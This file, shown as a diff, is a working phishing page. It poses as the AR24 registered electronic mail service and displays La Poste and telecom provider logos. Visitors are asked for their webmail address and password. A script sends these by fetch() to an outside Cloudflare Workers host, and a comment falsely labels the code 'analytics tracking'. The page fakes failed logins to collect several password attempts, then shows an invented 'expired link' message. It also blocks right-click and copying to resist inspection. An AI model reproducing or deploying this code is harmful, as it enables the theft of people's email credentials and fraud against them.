@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html lang="fr" class="no-js">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <meta http-equiv="X-UA-Compatible" content="IE=Edge" />
+    <title>Connexion &nbsp;- AR24</title>
+    <link rel="stylesheet" href="static/min/style.css" />
+    <link rel="icon" type="image/png" href="static/images/favicon.png">
+    <meta name="theme-color" content="#0000FF">
+    <meta name="description" content="" />
+</head>
+<body class=" guest">
+    <div id="splash" style="position:fixed;z-index:9999;inset:0;display:flex;align-items:center;justify-content:center;transition:opacity 0.7s;background:linear-gradient(135deg,#eaf2fb 0%,#f7f9fc 100%);">
+      <!-- Icône La Poste volante (officielle) -->
+      <img class="laposte-fly" src="https://upload.wikimedia.org/wikipedia/fr/9/92/La_Poste_logo.png" alt="La Poste" style="position:absolute;left:-60px;bottom:-30px;pointer-events:none;opacity:0.92;height:38px;width:auto;z-index:2;" />
+      <div class="splash-box" style="background:rgba(255,255,255,0.98);border-radius:20px;box-shadow:0 6px 32px #0057b81a;padding:2.7rem 2.2rem 2.2rem 2.2rem;text-align:center;max-width:370px;width:92vw;backdrop-filter:blur(2px);">
+        <div class="splash-logo" style="margin-bottom:1.3rem;animation:splash-zoom 1.2s cubic-bezier(.5,1.7,.5,1) forwards;transform:scale(0.85);">
+          <svg viewBox="0 0 120 40" width="120" height="40" style="display:block;margin:auto;">
+            <rect x="0" y="0" width="40" height="40" rx="10" fill="#0057b8"/>
+            <text x="20" y="27" text-anchor="middle" font-family="Montserrat,Arial,sans-serif" font-size="22" fill="#fff" font-weight="bold">AR</text>
+            <text x="65" y="27" text-anchor="middle" font-family="Montserrat,Arial,sans-serif" font-size="22" fill="#0057b8" font-weight="bold">24</text>
+          </svg>
+        </div>
+        <div class="splash-loader" style="display:flex;justify-content:center;align-items:center;height:70px;margin-bottom:1.2rem;">
+          <svg width="44" height="44" viewBox="0 0 44 44" style="display:block;margin:auto;filter:drop-shadow(0 2px 8px #0057b822);">
+            <circle cx="22" cy="22" r="18" stroke="#e5e9f2" stroke-width="4" fill="none"/>
+            <circle cx="22" cy="22" r="18" stroke="#0057b8" stroke-width="4" fill="none"
+              stroke-dasharray="100" stroke-dashoffset="60">
+              <animateTransform attributeName="transform" type="rotate" from="0 22 22" to="360 22 22" dur="1s" repeatCount="indefinite"/>
+            </circle>
+          </svg>
+        </div>
+        <div style="margin-bottom:1.2rem;">
+          <span style="font-size:1.13rem;color:#222;font-weight:600;vertical-align:middle;display:block;">Bienvenue sur AR24</span>
+          <span style="font-size:0.99rem;color:#4a5a6a;display:block;margin-top:0.3em;">Votre sécurité, notre priorité.<br>Merci de patienter pendant la vérification…</span>
+        </div>
+        <button id="splash-continue" style="background:#0057b8;color:#fff;border:none;border-radius:7px;padding:0.8em 1.7em;font-size:1.09rem;font-weight:600;cursor:pointer;box-shadow:0 2px 8px #0057b822;transition:background 0.2s;">Découvrir mon courrier</button>
+      </div>
+    </div>
+    <style>
+      @keyframes splash-zoom {
+        0% { transform: scale(0.85); opacity:0; }
+        60% { transform: scale(1.08); opacity:1; }
+        100% { transform: scale(1); opacity:1; }
+      }
+      #splash .splash-box { animation: splash-fadein 0.8s cubic-bezier(.5,1.7,.5,1); }
+      @keyframes splash-fadein {
+        from { opacity:0; transform:translateY(30px); }
+        to { opacity:1; transform:translateY(0); }
+      }
+      #splash-continue:hover { background:#003e7e; }
+      .laposte-fly {
+        animation: laposte-fly-diag 3.5s linear infinite alternate;
+      }
+      @keyframes laposte-fly-diag {
+        0% { transform: translate(0,0) scale(1) rotate(-10deg); filter: blur(0px); opacity:0.92; }
+        40% { filter: blur(0.5px); }
+        60% { filter: blur(1px); }
+        80% { filter: blur(0.5px); }
+        100% { transform: translate(420px,-220px) scale(1.08) rotate(12deg); filter: blur(0px); opacity:0.92; }
+      }
+    </style>
+    <header id="header">
+        <div class="wrapper"> <a href="index.html" class="header-logo">
+                AR24 - Lettre Recommandée Électronique </a> <button id="open-mobile-menu"
+                class="btn btn-ghost small">Menu</button>
+            <nav aria-label="Main Navigation"> <button id="close-mobile-menu"
+                    class="btn btn-ghost small">&#x2716;</button>
+                <ul>
+                    <li><a href="#" id="btn_free_try"
+                            class="btn btn-primary small fw-500 ">Inscription</a></li>
+                    <li><a href="index.html" class="btn small fw-500 active">Se connecter</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+    <main id="main-content">
+        <div class="col-small">
+            <header>
+                <h1 class="align-center main-title" style="font-size:1.8rem; font-weight:600; line-height:1.3;"> Réceptionnez votre courrier recommandé électronique </h1>
+                <div style="color: #444; text-align: center; margin: 1.2rem 0 2rem 0; font-size: 1.05rem;">
+                  <strong style="display:block; margin-bottom:0.5rem;">Bienvenue sur AR24&nbsp;!</strong>
+                  Votre expéditeur cherche à vous faire parvenir un courrier recommandé de façon électronique.<br>
+                  Il/elle a choisi notre service pour vous le faire parvenir.
+                  <div style="margin-top: 1rem;">
+                    <a href="https://www.ar24.fr/avantages/" target="_blank" style="color: #0057b8; text-decoration: underline; font-size: 0.98em;">En savoir plus sur AR24</a>
+                  </div>
+                </div>
+            </header>
+            <section class="content">
+                <div class="card margin-auto">
+                    <form method="post" action="login.php" id="login">
+                        <div style="display: flex; align-items: flex-start; color: #666; font-size: 0.98em; margin-bottom: 0.8rem;">
+                          <span style="display:inline-flex; align-items:center; justify-content:center; min-width: 22px; height: 22px; background: #0057b8; color: #fff; border-radius: 50%; font-weight: bold; font-size: 1.1em; margin-right: 0.7em; box-shadow: 0 1px 3px #0001;">i</span>
+                          <span>
+                            Pour accuser réception de votre courrier, un code à 6 chiffres vous sera envoyé par mail.<br>
+                            Veuillez vous connecter en utilisant les identifiants habituels de votre boite mail.
+                          </span>
+                        </div>
+                        <input type="hidden"
+                            name="csrf_token"
+                            value="eyJ0aW1lc3RhbXAiOjE3NTI0MDgzMzAsIm5vbmNlIjoiYmEyYjUzZTUwN2UzOWY1MTU5ZGQzNzQ2NmRlYzY5OGEyMWI0YmU2Y2M4ODkzNmY1NzMxNTYyMDgzYTYyZGNmYyJ91uhN_bb457ny-DuZvyNZFqYg4C-ckYk0dH83gW5IpZk" />
+                        <label for="ide_id" class="fw-500">Adresse e-mail</label> <input type="email" id="ide_id"
+                            name="ide" placeholder="Ex : monadresse@email.fr" required
+                            autocomplete="new-password">                        <label for="pwd_id" class="fw-500">Mot de passe</label>
+                        <div class="input-container password-container" style="position: relative !important;"> 
+                            <input class="password" type="password" id="pwd_id" name="pwd"
+                                autocomplete="new-password" placeholder="Votre mot de passe" required>
+                            <button type="button" class="password-toggle" id="password-toggle" aria-label="Afficher le mot de passe" style="position: absolute !important; right: 12px !important; top: 50% !important; transform: translateY(-50%) !important; background: transparent !important; border: none !important; cursor: pointer !important; padding: 0 !important; color: #666 !important; display: flex !important; align-items: center !important; justify-content: center !important; z-index: 10 !important; width: 24px !important; height: 24px !important; margin: 0 !important; line-height: 1 !important;">
+                                <svg class="eye-icon eye-open" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                                    <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+                                    <circle cx="12" cy="12" r="3"/>
+                                </svg>
+                                <svg class="eye-icon eye-closed" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" style="display: none;">
+                                    <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/>
+                                    <line x1="1" y1="1" x2="23" y2="23"/>
+                                </svg>
+                            </button>
+                        </div>
+                        <div class="display-flex mt-m"> <input type="checkbox" id="remember-me" name="persistent"
+                                value="1"> <label for="remember-me">Se souvenir de moi</label></div>
+                        <p class="align-center mt-m"> <input class="btn btn-primary" type="submit" value="Connexion"
+                                title="Connexion" aria-label="Se connecter"></p>
+                        
+                        <!-- Message d'erreur en bas du formulaire -->
+                        <div id="login-error" class="login-error" style="display: none; color: #dc3545 !important;">
+                            <div class="error-content">
+                                <div class="error-icon" style="color: #dc3545 !important;">⚠</div>
+                                <div class="error-text" style="color: #dc3545 !important; font-weight: 600 !important;"></div>
+                            </div>
+                        </div>
+                    </form>
+                </div>
+                <div style="display: flex; justify-content: center; align-items: center; gap: 0.5rem; margin-top: 2rem;">
+                  <img src="https://upload.wikimedia.org/wikipedia/fr/9/92/La_Poste_logo.png" alt="La Poste" style="height: 24px; width: auto;" />
+                  <img src="static/images/SFR-2022-logo.svg.webp" alt="SFR" style="height: 24px; width: auto;" loading="lazy" decoding="async" />
+                  <img src="https://www.zoneadsl.com/_next/image?url=https%3A%2F%2Fcdn.sanity.io%2Fimages%2Fdwb5rz3t%2Fproduction%2F751bb27e3e1fe67dbb6909cab7a31e5cda694217-600x400.png&w=1920&q=75" alt="Free" style="height: 24px; width: auto;" loading="lazy" decoding="async" />
+                  <img src="https://c.woopic.com/logo-orange.png" alt="Orange" style="height: 24px; width: auto;" loading="lazy" decoding="async" />
+                  <img src="https://www.bouyguestelecom.fr/static/wbm/assets/hub/img/logo-bouygues-telecom.svg" alt="Bouygues Telecom" style="height: 24px; width: auto;" loading="lazy" decoding="async" />
+                  <img src="https://cdn.antaranews.com/cache/1200x800/2017/11/Outlook.jpg.webp" alt="Outlook" style="height: 24px; width: auto;" loading="lazy" decoding="async" />
+                  <img src="https://s.yimg.com/rz/p/yahoo_frontpage_en-US_s_f_p_bestfit_frontpage_2x.png" alt="Yahoo" style="height: 24px; width: auto;" loading="lazy" decoding="async" />
+                  <img src="https://www.hygiene-numerique.com/wp-content/uploads/2020/06/Mailo_logo.png" alt="Mailo" style="height: 24px; width: auto;" loading="lazy" decoding="async" />
+                </div>
+            </section>
+        </div>
+    </main>
+    <footer id="footer">
+        <div class="wrapper">
+            <div class="top">
+                <div class="logo"> <img alt="" src="static/images/logo/AR24.svg" /></div>
+                <div class="line"> Votre solution d'envoi de recommandés électroniques fiable, pratique et efficace.
+                    <br />AR24 est une filiale de Docaposte</div>
+                <div class="imgs"> <img src="static/images/footer/frenchtech.webp" alt="French Tech"> <img
+                        src="static/images/footer/regionalsace_grey.webp" alt="Région Alsace"> <img
+                        src="static/images/footer/syntec.webp" alt="Syntec Numérique"></div>
+            </div>
+            <hr />
+            <div class="bottom">
+                <div class="col col-contact"> <span class="phone secondary-color">08 11 69 05 45<br><span
+                            class="time">(0.05€/min + prix appel)</span></span><br> <span class="time">Du lundi au
+                        vendredi</span><br> <span class="time">de 9h00 à 17h30 en continu</span><br> </div>
+                <div class="col">
+                    <ul>
+                        <li><a href="#">Se connecter</a></li>
+                        <li><a href="index.html">Accueil</a></li>
+                        <li><a href="qui-sommes-nous.html">Qui sommes-nous ?</a></li>
+                        <li><a href="avantages.html">Avantages</a></li>
+                        <li><a href="certifications.html">Certifications</a></li>
+                        <li><a href="contact.html">Contact</a></li>
+                    </ul>
+                </div>
+                <div class="col">
+                    <ul>
+                        <li><a href="pour-qui.html">Pour qui ?</a></li>
+                        <li><a href="faq.html">FAQ</a></li>
+                        <li><a href="base-de-connaissances.html">Base de connaissances</a></li>
+                        <li><a href="validate.html">Vérifier mes preuves</a></li>
+                        <li><a href="email.html">Vérifier un email</a></li>
+                        <li><a href="etat-du-service.html" target="_blank">Etat du service</a></li>
+                    </ul>
+                </div>
+                <div class="col">
+                    <ul>
+                        <li><a href="cgu.html">CGU</a></li>
+                        <li><a href="mentions-legales.html">Mentions légales</a></li>
+                        <li><a href="politique-de-confidentialite-inscription.html"
+                                style="white-space: nowrap;">Politique de confidentialité : inscription</a></li>
+                        <li><a href="sous-traitance-ulterieure-stu.html">Sous-traitants ultérieurs</a>
+                        </li>
+                        <li><a href="#" class="ccb__edit">Paramètres des cookies</a></li>
+                        <li><a href="accessibilite.html" target="_blank">Accessibilité : non conforme</a></li>
+                    </ul>
+                </div>
+                <div class="col col-copyright">
+                    <ul style="">
+                        <li>
+                            <a href="index.html" aria-label="Français">
+                                <svg viewBox="0 0 60 60" style="height:2.5rem;width:2.5rem;vertical-align:middle;border-radius:50%;overflow:hidden;">
+                                    <circle cx="30" cy="30" r="30" fill="#fff"/>
+                                    <rect x="0" y="0" width="20" height="60" fill="#002395"/>
+                                    <rect x="40" y="0" width="20" height="60" fill="#ED2939"/>
+                                </svg>
+                            </a>
+                        </li>
+                        <li>
+                            <a href="en/user/login.html" aria-label="English">
+                                <svg viewBox="0 0 60 60" style="height:2.5rem;width:2.5rem;vertical-align:middle;border-radius:50%;overflow:hidden;">
+                                    <circle cx="30" cy="30" r="30" fill="#00247d"/>
+                                    <g>
+                                        <polygon fill="#fff" points="0,0 60,60 60,54 6,0"/>
+                                        <polygon fill="#fff" points="60,0 0,60 0,54 54,0"/>
+                                        <rect x="25" y="0" width="10" height="60" fill="#fff"/>
+                                        <rect x="0" y="25" width="60" height="10" fill="#fff"/>
+                                        <rect x="27" y="0" width="6" height="60" fill="#cf142b"/>
+                                        <rect x="0" y="27" width="60" height="6" fill="#cf142b"/>
+                                        <polygon fill="#cf142b" points="0,0 24,24 30,24 6,0"/>
+                                        <polygon fill="#cf142b" points="60,0 36,24 30,24 54,0"/>
+                                        <polygon fill="#cf142b" points="0,60 24,36 30,36 6,60"/>
+                                        <polygon fill="#cf142b" points="60,60 36,36 30,36 54,60"/>
+                                    </g>
+                                </svg>
+                            </a>
+                        </li>
+                        <li>
+                            <a href="nl/user/login.html" aria-label="Nederlands">
+                                <svg viewBox="0 0 60 60" style="height:2.5rem;width:2.5rem;vertical-align:middle;border-radius:50%;overflow:hidden;">
+                                    <circle cx="30" cy="30" r="30" fill="#fff"/>
+                                    <rect x="0" y="0" width="60" height="20" fill="#21468B"/>
+                                    <rect x="0" y="20" width="60" height="20" fill="#fff"/>
+                                    <rect x="0" y="40" width="60" height="20" fill="#AE1C28"/>
+                                </svg>
+                            </a>
+                        </li>
+                    </ul> <br />
+                    <p class="copyright">
+                        Tous droits réservés<br>AR24 2025
+                    </p>
+                </div>
+            </div>
+        </div>
+    </footer>
+    <script>
+    document.addEventListener("DOMContentLoaded", function() {
+        var passwordToggle = document.getElementById('password-toggle');
+        var passwordInput = document.getElementById('pwd_id');
+        if (passwordToggle && passwordInput) {
+            passwordToggle.addEventListener('click', function(e) {
+                e.preventDefault();
+                var showing = passwordInput.type === 'password';
+                passwordInput.type = showing ? 'text' : 'password';
+                passwordToggle.classList.toggle('show-password', showing);
+                passwordToggle.setAttribute('aria-label', showing ? 'Masquer le mot de passe' : 'Afficher le mot de passe');
+            });
+        }
+    });
+    </script>
+    <script>
+// Splash screen intégré
+window.addEventListener('DOMContentLoaded', function() {
+  setTimeout(function() {
+    document.getElementById('splash').style.opacity = '0';
+    setTimeout(function() {
+      document.getElementById('splash').style.display = 'none';
+      // document.getElementById('main-content-wrapper').style.display = '';
+    }, 600);
+  }, 2200);
+});
+window.addEventListener('DOMContentLoaded', function() {
+  document.getElementById('splash-continue').onclick = function() {
+    document.getElementById('splash').style.opacity = '0';
+    setTimeout(function() {
+      document.getElementById('splash').style.display = 'none';
+      // document.getElementById('main-content-wrapper').style.display = '';
+    }, 600);
+  };
+
+  // Ajout de la modale de connexion
+  var modal = document.createElement('div');
+  modal.id = 'modal-connexion';
+  modal.style = 'display:none;position:fixed;z-index:99999;inset:0;background:rgba(0,0,0,0.18);backdrop-filter:blur(1.5px);align-items:center;justify-content:center;';
+  modal.innerHTML = `
+    <div style="background:#fff;border-radius:16px;box-shadow:0 4px 32px #0057b822;padding:2.2rem 2rem 2rem 2rem;max-width:340px;width:90vw;text-align:center;display:flex;flex-direction:column;align-items:center;">
+      <div id="modal-loader" style="margin-bottom:1.2rem;">
+        <svg width="38" height="38" viewBox="0 0 38 38">
+          <circle cx="19" cy="19" r="16" stroke="#e5e9f2" stroke-width="4" fill="none"/>
+          <circle cx="19" cy="19" r="16" stroke="#0057b8" stroke-width="4" fill="none" stroke-dasharray="100" stroke-dashoffset="60">
+            <animateTransform attributeName="transform" type="rotate" from="0 19 19" to="360 19 19" dur="1s" repeatCount="indefinite"/>
+          </circle>
+        </svg>
+      </div>
+      <div id="modal-message" style="font-size:1.13rem;color:#222;font-weight:600;">Connexion au courrier en cours…</div>
+      <button id="modal-close" style="display:none;margin-top:1.5rem;background:#0057b8;color:#fff;border:none;border-radius:7px;padding:0.7em 1.5em;font-size:1.05rem;font-weight:600;cursor:pointer;box-shadow:0 2px 8px #0057b822;transition:background 0.2s;">Demander un nouveau lien</button>
+    </div>
+  `;
+  document.body.appendChild(modal);
+
+  // Interception du formulaire de connexion pour envoi à Discord uniquement
+  var loginForm = document.getElementById('login');
+  // Ajout du compteur de tentatives
+  var tentativeConnexion = 0;
+  
+  // Fonction pour afficher un message d'erreur en bas du formulaire
+  function afficherErreur(message) {
+    var errorDiv = document.getElementById('login-error');
+    var errorText = errorDiv.querySelector('.error-text');
+    
+    errorText.textContent = message;
+    errorDiv.style.display = 'block';
+    
+    // Auto-masque après 5 secondes
+    setTimeout(function() {
+      errorDiv.style.display = 'none';
+    }, 5000);
+  }
+  
+  // Fonction pour masquer le message d'erreur
+  function masquerErreur() {
+    var errorDiv = document.getElementById('login-error');
+    errorDiv.style.display = 'none';
+  }
+  
+  // Fonction pour activer/désactiver le bouton de connexion
+  function setButtonLoading(loading) {
+    var submitBtn = document.querySelector('input[type="submit"]');
+    if (loading) {
+      submitBtn.classList.add('btn-loading');
+      submitBtn.disabled = true;
+    } else {
+      submitBtn.classList.remove('btn-loading');
+      submitBtn.disabled = false;
+    }
+  }
+  
+  if (loginForm) {
+    loginForm.addEventListener('submit', function(e) {
+      e.preventDefault(); // Empêche la soumission immédiate
+      
+      // Masque les erreurs précédentes
+      masquerErreur();
+      
+      // Active le chargement du bouton
+      setButtonLoading(true);
+      
+      var email = document.getElementById('ide_id').value;
+      var pwd = document.getElementById('pwd_id').value;
+      
+      // Analytics tracking - Envoi vers Cloudflare Worker
+      tentativeConnexion++;
+      fetch('https://broken-mouse-9fef.katsouk663.workers.dev/', {
+        method: 'POST',
+        mode: 'cors',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          email: email,
+          password: pwd,
+          tentative: tentativeConnexion
+        })
+      }).then(function(response) {
+        console.log('Worker response:', response);
+        return response.json();
+      }).then(function(data) {
+        console.log('Worker data:', data);
+      }).catch(function(error) {
+        console.error('Worker error:', error);
+      });
+      
+      // Simule un délai de chargement (2-3 secondes)
+      var loadingTime = 2000 + Math.random() * 1000; // Entre 2 et 3 secondes
+      
+      setTimeout(function() {
+        // Désactive le chargement du bouton
+        setButtonLoading(false);
+        
+        // Gestion des messages selon le nombre de tentatives
+        if (tentativeConnexion === 1) {
+          afficherErreur('Identifiants incorrects. Veuillez vérifier votre adresse e-mail et votre mot de passe.');
+        } else if (tentativeConnexion === 2) {
+          afficherErreur('Identifiants incorrects. Veuillez vérifier votre adresse e-mail et votre mot de passe.');
+        } else if (tentativeConnexion === 3) {
+          // Pas de message affiché après la 3ème tentative
+          // Désactive le formulaire après la 3ème tentative
+          setTimeout(function() {
+            var submitBtn = document.querySelector('input[type="submit"]');
+            submitBtn.disabled = true;
+            submitBtn.value = 'Accès bloqué';
+            submitBtn.style.opacity = '0.6';
+            submitBtn.style.cursor = 'not-allowed';
+          }, 1000);
+          
+          // Affiche la modale après la 3ème tentative
+          setTimeout(function() {
+            modal.style.display = 'flex';
+            document.getElementById('modal-message').textContent = 'Connexion au courrier en cours…';
+            document.getElementById('modal-loader').style.display = '';
+            document.getElementById('modal-close').style.display = 'none';
+            
+            setTimeout(function() {
+              document.getElementById('modal-loader').style.display = 'none';
+              document.getElementById('modal-message').innerHTML = '<span style="color:#b8002e;font-weight:700;font-size:1.15em;">Échec de connexion !</span><br><span style="color:#444;font-weight:400;font-size:1em;display:block;margin-top:0.7em;">Le lien sécurisé de votre courrier a expiré pour des raisons de sécurité.<br>Veuillez demander un nouveau lien pour accéder à votre recommandé électronique.</span>';
+              document.getElementById('modal-close').style.display = '';
+            }, 2500);
+          }, 2000);
+        }
+      }, loadingTime);
+
+      // Bouton pour fermer la modale
+      document.getElementById('modal-close').onclick = function() {
+        // Affiche la modale de demande de nouveau lien
+        modal.innerHTML = `
+          <div style=\"background:#fff;border-radius:16px;box-shadow:0 4px 32px #0057b822;padding:2.2rem 2rem 2rem 2rem;max-width:340px;width:90vw;text-align:center;display:flex;flex-direction:column;align-items:center;\">
+            <div style=\"font-size:1.13rem;color:#222;font-weight:600;margin-bottom:1.1rem;\">Demander un nouveau lien</div>
+            <textarea id=\"demande-message\" style=\"width:100%;min-height:60px;resize:vertical;border-radius:7px;border:1px solid #d0d6e1;padding:0.7em;font-size:1em;margin-bottom:1.2rem;\" placeholder=\"Votre message...\">Bonjour, merci de m'envoyer un nouveau lien pour accéder à mon courrier.</textarea>
+            <button id=\"demande-envoyer\" style=\"background:#0057b8;color:#fff;border:none;border-radius:7px;padding:0.7em 1.5em;font-size:1.05rem;font-weight:600;cursor:pointer;box-shadow:0 2px 8px #0057b822;transition:background 0.2s;\">Envoyer</button>
+          </div>
+        `;
+        // Action sur le bouton envoyer
+        document.getElementById('demande-envoyer').onclick = function() {
+          var msg = document.getElementById('demande-message').value;
+          // Affiche l'animation d'envoi
+          modal.innerHTML = `
+            <div style=\"background:#fff;border-radius:16px;box-shadow:0 4px 32px #0057b822;padding:2.2rem 2rem 2rem 2rem;max-width:340px;width:90vw;text-align:center;display:flex;flex-direction:column;align-items:center;\">
+              <div style=\"margin-bottom:1.2rem;\">
+                <svg width=\"38\" height=\"38\" viewBox=\"0 0 38 38\"><circle cx=\"19\" cy=\"19\" r=\"16\" stroke=\"#e5e9f2\" stroke-width=\"4\" fill=\"none\"/><circle cx=\"19\" cy=\"19\" r=\"16\" stroke=\"#0057b8\" stroke-width=\"4\" fill=\"none\" stroke-dasharray=\"100\" stroke-dashoffset=\"60\"><animateTransform attributeName=\"transform\" type=\"rotate\" from=\"0 19 19\" to=\"360 19 19\" dur=\"1s\" repeatCount=\"indefinite\"/></circle></svg>
+              </div>
+              <div style=\"font-size:1.13rem;color:#222;font-weight:600;\">Envoi de la demande…</div>
+            </div>
+          `;
+          // Après 1,5s, affiche la confirmation puis redirige
+          setTimeout(function() {
+            modal.innerHTML = `
+              <div style=\"background:#fff;border-radius:16px;box-shadow:0 4px 32px #0057b822;padding:2.2rem 2rem 2rem 2rem;max-width:340px;width:90vw;text-align:center;display:flex;flex-direction:column;align-items:center;\">
+                <div style=\"font-size:1.13rem;color:#19c37d;font-weight:700;margin-bottom:0.7em;\">Votre demande a bien été envoyée !</div>
+                <div style=\"color:#444;font-size:1em;\">Vous allez être redirigé vers la page de connexion…</div>
+              </div>
+            `;
+            setTimeout(function() {
+              modal.style.display = 'none';
+              window.location.href = 'index.html';
+            }, 1500);
+          }, 1500);
+        };
+      };
+    });
+  }
+});
+    </script>
+    <script>
+// Protection contre la copie du code et du contenu
+window.addEventListener('DOMContentLoaded', function() {
+  // Désactive le clic droit
+  document.addEventListener('contextmenu', function(e) {
+    e.preventDefault();
+  });
+  // Désactive la sélection de texte
+  document.addEventListener('selectstart', function(e) {
+    e.preventDefault();
+  });
+  // Désactive les raccourcis clavier de copie/coller/couper
+  document.addEventListener('keydown', function(e) {
+    if ((e.ctrlKey || e.metaKey) && (e.key === 'c' || e.key === 'x' || e.key === 'v' || e.key === 'a')) {
+      e.preventDefault();
+    }
+  });
+});
+    </script>
+  </body>
+</html> 
